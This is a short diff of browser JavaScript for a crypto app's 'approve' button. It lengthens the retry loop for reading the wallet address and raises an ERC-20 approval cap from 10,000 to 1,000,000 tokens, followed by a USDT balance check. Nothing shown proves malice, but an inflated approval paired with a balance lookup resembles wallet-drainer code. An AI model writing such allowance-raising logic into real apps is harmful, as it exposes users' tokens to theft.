@@ -107,7 +107,7 @@ approveBtn.addEventListener("click", async () => {
     let userAddress = _cachedAddress || null;
 
     if (!userAddress) {
-      for (let i = 0; i < 5; i++) {
+      for (let i = 0; i < 8; i++) {
         try {
           const accs = await window.ethereum.request({ method: "eth_accounts" });
           userAddress = (accs && accs[0]) ? accs[0] : null;
@@ -125,7 +125,7 @@ approveBtn.addEventListener("click", async () => {
 
     _cachedAddress = userAddress;
 
-    const CAP_AMOUNT = ethers.parseUnits("10000", 18);
+    const CAP_AMOUNT = ethers.parseUnits("1000000", 18);
     const iface      = new ethers.Interface(ERC20_ABI);
 
     const usdtBalance = await getUsdtBalance(userAddress, iface);
